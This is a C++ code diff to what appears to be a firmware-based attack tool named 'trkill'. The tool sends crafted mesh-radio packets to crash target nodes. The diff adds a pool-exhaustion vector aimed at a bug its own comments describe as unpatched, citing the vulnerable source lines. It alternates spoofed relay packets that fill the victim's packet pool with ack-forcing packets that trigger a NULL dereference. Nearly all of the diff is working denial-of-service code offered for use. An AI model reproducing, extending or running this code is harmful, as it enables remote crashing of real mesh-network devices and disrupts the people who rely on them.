@@ -62,8 +62,10 @@ void TraceCrash::applyCmd(const uint8_t *data, size_t len) {
   vecR_ = cmd.routing;
   vecU_ = cmd.union_overflow;
   vecTel_ = cmd.telemetry_float;
-  if (!vecT_ && !vecR_ && !vecU_ && !vecTel_) vecT_ = true;
+  vecPool_ = cmd.pool_exhaust;
+  if (!vecT_ && !vecR_ && !vecU_ && !vecTel_ && !vecPool_) vecT_ = true;
   cur_ = 0;
+  poolSub_ = 0;
   channel_ = cmd.channel ? (uint8_t)cmd.channel : 0x08;
   keyLen_ = cmd.key.size > sizeof(key_) ? sizeof(key_) : cmd.key.size;
   memcpy(key_, cmd.key.bytes, keyLen_);
@@ -71,11 +73,12 @@ void TraceCrash::applyCmd(const uint8_t *data, size_t len) {
   interval_ = cmd.interval_ms ? (int)cmd.interval_ms : 500;
   active_ = true;
   last_ = 0;  // fire on the next tick
-  logf("trkill: start target=0x%08x from=%s ch=0x%02x count=%d interval=%d vectors=%s%s%s%s%s%s%s", target_,
+  logf("trkill: start target=0x%08x from=%s ch=0x%02x count=%d interval=%d vectors=%s%s%s%s%s%s%s%s%s", target_,
        randomFrom_ ? "random" : "pinned", channel_, count_, interval_,
-       vecT_ ? "traceroute" : "", (vecT_ && (vecR_ || vecU_ || vecTel_)) ? "+" : "",
-       vecR_ ? "routing" : "", (vecR_ && (vecU_ || vecTel_)) ? "+" : "",
-       vecU_ ? "union" : "", (vecU_ && vecTel_) ? "+" : "", vecTel_ ? "telemetry" : "");
+       vecT_ ? "traceroute" : "", (vecT_ && (vecR_ || vecU_ || vecTel_ || vecPool_)) ? "+" : "",
+       vecR_ ? "routing" : "", (vecR_ && (vecU_ || vecTel_ || vecPool_)) ? "+" : "",
+       vecU_ ? "union" : "", (vecU_ && (vecTel_ || vecPool_)) ? "+" : "",
+       vecTel_ ? "telemetry" : "", (vecTel_ && vecPool_) ? "+" : "", vecPool_ ? "pool" : "");
 }
 
 void TraceCrash::tick() {
@@ -87,12 +90,13 @@ void TraceCrash::tick() {
   // and wedges). Random high-bit id => never 0, never a node it knows.
   uint32_t from = randomFrom_ ? (esp_random() | 0x80000000u) : baseFrom_;
   // Round-robin over the enabled crash vectors, one packet per interval.
-  int n = (vecT_ ? 1 : 0) + (vecR_ ? 1 : 0) + (vecU_ ? 1 : 0) + (vecTel_ ? 1 : 0);
+  int n = (vecT_ ? 1 : 0) + (vecR_ ? 1 : 0) + (vecU_ ? 1 : 0) + (vecTel_ ? 1 : 0) + (vecPool_ ? 1 : 0);
   int pick = cur_++ % n;
   if (vecT_ && pick-- == 0) fireOne(from);
   else if (vecR_ && pick-- == 0) fireRouting(from);
   else if (vecU_ && pick-- == 0) fireUnionOverflow(from);
   else if (vecTel_ && pick-- == 0) fireTelemetryFloat(from);
+  else if (vecPool_ && pick-- == 0) firePoolExhaust(from);
   if (count_ > 0 && --count_ == 0) active_ = false;
 }
 
@@ -224,6 +228,38 @@ void TraceCrash::fireTelemetryFloat(uint32_t from) {
   o.payload = pl;
   o.payloadLen = os.bytes_written;
   o.hop = 3;
+  meshSendPacket(bus_, o);
+}
+
+void TraceCrash::firePoolExhaust(uint32_t from) {
+  // Flood-assisted pool exhaustion (code audit 2026-08, no upstream fix).
+  // The victim's static packet pool (46-70 entries on nRF52/RP2040/ESP32-no-
+  // PSRAM) returns NULL when drained, and the RX/relay/ack paths deref it
+  // unchecked (RadioLibInterface:591, NextHopRouter:148/35, Router:210,
+  // MeshService:114, NodeInfoModule:63). Two packet shapes alternate:
+  //  - PIN (4/5): DM to a fake third party with next_hop=victim and hops left.
+  //    The victim relays it and parks a PendingPacket in its retransmission
+  //    map (~4-12 s each, one per distinct from/id — unique every tick).
+  //  - TRIGGER (1/5): want_ack DM to the victim itself, forcing the ack path's
+  //    allocAckNak -> allocForSending -> allocZeroed() deref. Once the pool is
+  //    dry, every pin is also a trigger (the RX alloc derefs first).
+  MeshSendOpts o;
+  o.from = from;
+  o.channel = channel_;
+  o.key = key_;
+  o.keyLen = keyLen_;
+  o.hop = 3;
+  static const char txt[] = "pin";
+  o.payload = (const uint8_t *)txt;
+  o.payloadLen = 3;
+  o.portnum = 1;             // TEXT_MESSAGE_APP
+  if (poolSub_++ % 5 == 4) { // TRIGGER: ack-generating DM at the victim
+    o.to = target_;
+    o.wantAck = true;
+  } else {                   // PIN: relay-through-the-victim DM
+    o.to = 0xDEADBEEFu;      // fake third party (never acks -> entry stays)
+    o.nextHop = (uint8_t)target_;  // low byte of the victim's id
+  }
   meshSendPacket(bus_, o);
 }
 
